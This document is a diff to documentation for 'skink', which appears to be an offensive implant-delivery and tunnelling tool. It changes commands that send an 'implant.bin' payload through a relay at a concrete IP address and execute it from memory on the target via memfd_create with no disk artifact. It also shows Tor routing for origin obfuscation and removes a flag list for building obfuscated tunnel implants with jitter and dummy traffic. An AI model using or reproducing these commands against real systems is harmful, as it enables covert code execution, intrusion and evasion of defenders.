@@ -46,7 +46,7 @@ Deliver a binary payload through skink's encrypted file transfer (PAKE + NaCl se
 skink send implant.bin --relay 72.167.221.234:9009 --code "secure-code-here"
 
 # Target side: receive the payload
-skink receive --relay 72.167.221.234:9009 --code "secure-code-here" --yes
+SKINK_SECRET="secure-code-here" skink --relay 72.167.221.234:9009 --yes
 ```
 
 ### Deliver through Tor (origin obfuscation)
@@ -60,8 +60,12 @@ skink --socks5 127.0.0.1:9050 send --relay target.onion:9009 \
 
 Set Go's soft memory limit to prevent OOM on low-RAM targets or containers:
 
+Deliver and execute a payload from memory. On Linux, uses `memfd_create` +
+`execveat` — no disk artifact. The code is passed via the `SKINK_SECRET`
+environment variable on both sender and receiver.
+
 ```bash
-skink --memlimit 64 receive --relay relay:9009 --code "code" --memexec --yes
+skink --memlimit 64 --relay relay:9009 --memexec --yes
 ```
 
 The payload is encrypted with XChaCha20-Poly1305 before transmission.
@@ -77,7 +81,7 @@ After receiving a binary, execute it from memory without leaving a disk artifact
 
 ```bash
 # On target: receive and execute from memory
-skink receive --relay 72.167.221.234:9009 --code "code" --memexec --yes
+SKINK_SECRET="code" skink --relay 72.167.221.234:9009 --memexec --yes
 ```
 
 The received binary is:
@@ -385,23 +389,7 @@ everything is compiled into the binary at build time.
 | **SOCKS5 proxy** | `skink payload socks` | Registers SOCKS5 tunnel on relay — no local listener needed |
 | **Windows DLL** | `skink payload dll` | c-shared DLL exporting `StartTunnel()` |
 
-### Common options (all types)
-
-```bash
---relay value              tunnel relay server address (default: "127.0.0.1:9090")
---pass value               relay password (default: "pass123")
---subdomain value          requested subdomain (random if empty)
---password value           tunnel Basic Auth password
---transport value          transport protocol: tcp, wss, quic (default: "tcp")
---heartbeat value          heartbeat interval in seconds (default: 30)
---jitter value             heartbeat jitter fraction, 0.0-1.0 (default: 0.4)
---dummy-traffic value      dummy heartbeat interval, e.g. 30s
---outfile value, -o value  output path (default: auto-named)
---os value                 target OS: linux, windows, darwin (default: "linux")
---arch value               target arch: amd64, arm64, 386, arm (default: "amd64")
---garble                   obfuscate with garble -literals -tiny -seed=random
---socks5-port value        local SOCKS5 listener port (socks only, default: 1080)
-```
+> For the complete flag reference, see [README.md](../README.md).
 
 ### Examples
 
